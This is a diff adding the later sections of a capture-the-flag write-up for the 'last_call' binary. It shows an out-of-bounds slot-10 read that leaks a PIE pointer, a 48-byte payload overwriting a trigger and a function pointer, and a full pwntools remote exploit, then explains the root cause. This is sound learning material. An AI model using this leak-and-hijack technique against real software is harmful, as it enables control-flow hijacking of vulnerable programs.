@@ -149,3 +149,213 @@ Function pointer
 Adjacent cleared memory
 
 
+5. Finding the Hidden Function
+
+Inspect the hidden function:
+
+objdump -d -M intel --disassemble=open_vault_for_real last_call
+
+The function opens flag.txt, reads its contents and prints them.
+
+Now inspect closing_time:
+
+objdump -d -M intel --disassemble=closing_time last_call
+
+Its logic is effectively:
+
+if (*(int *)(cabinet + 0x1e0) != 0) {
+    function_pointer = *(void **)(cabinet + 0x1e8);
+    function_pointer();
+} else {
+    closing_jingle();
+}
+
+This means we can overwrite the trigger and function pointer using slot 10.
+
+6. PIE Address Leak
+
+Since PIE is enabled, static function offsets cannot directly be used as runtime addresses.
+
+Fortunately, viewing slot 10 exposes the adjacent function pointer.
+
+Run:
+
+printf '2\n10\n4\n' | ./last_call
+
+Example output:
+
+[slot 10] raw dump (48 bytes):
+00 00 00 00 00 00 00 00 b3 79 45 88 76 75 00 00
+
+The eight bytes:
+
+b3 79 45 88 76 75 00 00
+
+represent the little-endian runtime address of closing_jingle.
+
+Convert it using:
+
+closing = u64(data[8:16])
+
+Known ELF offsets:
+
+closing_jingle       = 0x89b3
+open_vault_for_real  = 0x89cd
+
+Calculate the target runtime address:
+
+open_vault = closing + 0x1a
+
+Because:
+
+0x89cd - 0x89b3 = 0x1a
+7. Exploitation
+
+The payload overwrites the adjacent global state.
+
+Memory layout of the 48-byte payload:
+
+Offset
+
+Size
+
+Data
+
+0x00
+
+4 bytes
+
+AAAA — non-zero trigger
+
+0x04
+
+4 bytes
+
+BBBB
+
+0x08
+
+8 bytes
+
+Runtime address of open_vault_for_real
+
+0x10
+
+16 bytes
+
+Padding
+
+0x20
+
+4 bytes
+
+Padding
+
+0x24
+
+12 bytes
+
+Padding
+
+7.1 Complete Remote Exploit
+
+Save the following script as exploit.py:
+
+from pwn import *
+
+context.log_level = 'info'
+context.arch = 'amd64'
+
+HOST = '154.57.164.77'
+PORT = 32233
+
+p = remote(HOST, PORT)
+
+try:
+    # Step 1: Leak closing_jingle pointer
+    p.sendlineafter(b'> ', b'2')
+    p.sendlineafter(b'slot (0-9): ', b'10')
+    p.recvuntil(b'[slot 10] raw dump (48 bytes):\n')
+
+    data = bytes.fromhex(p.recvline().decode().strip())
+
+    closing_jingle = u64(data[8:16])
+    open_vault = closing_jingle + 0x1a
+
+    log.success(f"closing_jingle: {hex(closing_jingle)}")
+    log.success(f"open_vault_for_real: {hex(open_vault)}")
+
+    # Step 2: Construct 48-byte payload
+    payload  = b'AAAA'
+    payload += b'BBBB'
+    payload += p64(open_vault)
+    payload  = payload.ljust(32, b'C')
+    payload += b'D' * 4
+    payload += b'E' * 12
+
+    assert len(payload) == 48
+
+    # Step 3: Overwrite slot 10
+    p.sendlineafter(b'> ', b'1')
+    p.sendlineafter(b'slot (0-9): ', b'10')
+    p.recvuntil(b'jingle_ptr[8]):')
+    p.send(payload)
+
+    # Step 4: Trigger hidden function
+    p.sendlineafter(b'> ', b'3')
+
+    # Step 5: Receive flag
+    p.interactive()
+
+except EOFError:
+    log.failure("Connection closed unexpectedly")
+
+finally:
+    p.close()
+
+Run:
+
+python3 exploit.py
+
+8. Exploitation Result
+
+The local testing binary returned:
+
+[cabinet] something ancient grinds, and the real vault finally gives way...
+
+HTB{f4k3_fl4g_4_t3st1ng}
+
+This was the local testing flag.
+
+The same exploit was then executed against the remote HTB instance, successfully retrieving the actual challenge flag.
+
+9. Root Cause
+
+The vulnerability comes from an incorrect boundary check.
+
+The program accepts slot 10 even though only slots 0–9 are legitimate leaderboard entries.
+
+Because the program calculates the memory address using:
+
+cabinet + slot * 0x30
+
+selecting slot 10 allows access to adjacent global state.
+
+The vulnerability becomes exploitable because the same out-of-bounds area contains both a trigger variable and an indirect function pointer.
+
+10. Key Takeaways
+
+Incorrect array boundary validation can cause out-of-bounds memory access.
+
+Global variables located next to arrays can become vulnerable.
+
+Information disclosure can defeat PIE address randomization.
+
+Function pointers can create powerful control-flow hijacking opportunities.
+
+Reverse engineering with nm, objdump, and checksec helps identify hidden functionality.
+
+Challenge completed successfully.
+
+
+
